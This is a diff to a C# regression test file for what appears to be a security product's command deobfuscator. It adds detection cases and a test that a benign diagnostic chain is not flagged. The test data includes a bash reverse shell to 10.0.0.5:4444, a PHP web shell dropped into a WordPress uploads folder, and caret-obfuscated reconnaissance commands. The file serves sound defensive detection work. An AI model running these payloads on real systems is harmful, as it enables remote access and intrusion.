@@ -12,7 +12,8 @@ namespace LockTier.Presentation.Tests;
 public sealed class DecepticonWave6TtpRegressionTests
 {
     [Theory]
-    [InlineData("whoami; ipconfig")]
+    [InlineData("whoami; ipconfig; systeminfo")]
+    [InlineData("whoami; net user")]
     [InlineData("w^h^o^a^m^i && net user && systeminfo")]
     [InlineData("bash -i >& /dev/tcp/10.0.0.5/4444 0>&1")]
     [InlineData("echo '<?php system($_GET[\"c\"]); ?>' > /var/www/html/wp-content/uploads/x.php")]
@@ -23,6 +24,15 @@ public sealed class DecepticonWave6TtpRegressionTests
 
         Assert.NotNull(match);
         Assert.StartsWith("ioc:script:", match!.Indicator, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public void CommandDeobfuscator_allows_benign_two_signal_diagnostic_chain_per_F18()
+    {
+        var normalized = CommandDeobfuscator.NormalizeAndDecode("whoami; ipconfig");
+        var match = CommandDeobfuscator.EvaluateNormalized(normalized);
+
+        Assert.Null(match);
     }
 
     [Theory]
